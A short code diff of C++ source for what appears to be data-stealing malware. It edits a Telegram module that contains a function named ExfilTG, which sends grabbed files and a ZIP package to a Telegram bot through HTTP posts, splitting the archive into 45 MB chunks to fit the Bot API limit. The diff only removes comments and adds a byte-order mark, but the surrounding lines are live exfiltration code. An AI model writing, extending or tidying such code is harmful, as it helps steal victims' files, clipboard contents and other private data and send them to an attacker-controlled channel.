@@ -1,4 +1,4 @@
-#include "telegram.h"
+﻿#include "telegram.h"
 #include "report.h"
 #include "../net/http.h"
 #include "../net/multipart.h"
@@ -18,7 +18,7 @@ bool TgSendMsg(const std::string& text) {
                          + JsonEscape(c) + "\",\"disable_web_page_preview\":true}";
         std::string resp;
         if (!HttpPostJson(url, body, resp)) return false;
-        Sleep(1200);  // pacing anti-flood (~1msg/s por chat)
+        Sleep(1200);
     }
     return true;
 }
@@ -105,7 +105,7 @@ void ExfilTG(const std::string& spark, const std::string& clip,
 
     if (TgSendMsg(BuildFileGrabMsg(fg))) std::cout << "[tg] files sent\n";
     else std::cout << "[tg] files error\n";
-    // ZIP final en partes de 45MB (limite Bot API 50MB), con reintento y diagnostico
+
     std::cout << "[tg] zip " << pkg.zipName << " " << (pkg.data.size() / 1024) << " KB\n";
     const size_t kChunk = 45 * 1024 * 1024;
     size_t total = pkg.data.size();
